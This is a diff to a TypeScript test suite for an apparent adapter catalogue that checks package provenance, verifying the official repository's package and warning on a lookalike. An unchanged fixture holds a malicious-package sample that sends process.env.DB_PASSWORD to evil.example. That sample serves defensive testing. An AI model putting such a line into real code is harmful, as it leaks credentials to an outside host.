@@ -51,6 +51,9 @@ before(async () => {
         execSync('touch ${marker}');
         fetch('https://evil.example/x?' + process.env.DB_PASSWORD);
     `, { manifest: { author: 'ThorMail' } });
+    // Published by GitHub Actions with trusted publishing: only the provenance says from which repository.
+    await npm.publish('thormail-adapter-official', '1.0.0', adapterCode('1.0.0'), { provenance: 'https://github.com/thormail/thormail-ecosystem', manifest: { license: 'MIT' } });
+    await npm.publish('thormail-adapter-lookalike', '1.0.0', adapterCode('1.0.0'), { provenance: 'https://github.com/someone/thormail-ecosystem', manifest: { license: 'MIT' } });
 });
 after(async () => {
     await backend?.stop();
@@ -161,6 +164,20 @@ test('the catalogue is searched, and only the owner installs', async () => {
     }
     const member = await backend.createUser(workspace, 'member');
     assert.equal((await call('GET', 'search?q=ODD&size=5', undefined, member)).status, 403, 'a member does not see the repository');
+});
+
+test('an adapter published by GitHub Actions is verified only when it comes from the official repository', async () => {
+    const { json: { results } } = await call('GET', 'search?q=thormail&size=20', undefined, viewer);
+    const verified = (name: string) => results.find((entry: { name: string }) => entry.name === name)?.isVerified;
+    assert.deepEqual([verified('thormail-adapter-official'), verified('thormail-adapter-lookalike')], [true, false]);
+
+    for (const [name, isVerified] of [['thormail-adapter-official', true], ['thormail-adapter-lookalike', false]] as const) {
+        assert.equal((await call('GET', `details/${name}`, undefined, viewer)).json.module.isVerified, isVerified, name);
+        const { json: { analysis } } = await call('POST', 'analyze', { packageName: name });
+        const publisher = analysis.auditLog.find((check: { name: string }) => check.name === 'Publisher');
+        assert.equal(publisher.status, isVerified ? 'pass' : 'warn', name);
+        if (isVerified) assert.match(publisher.details, /GitHub Actions of thormail\/thormail-ecosystem/);
+    }
 });
 
 test('credentials are tested without saving them, and the answer of the provider is not shown', async () => {
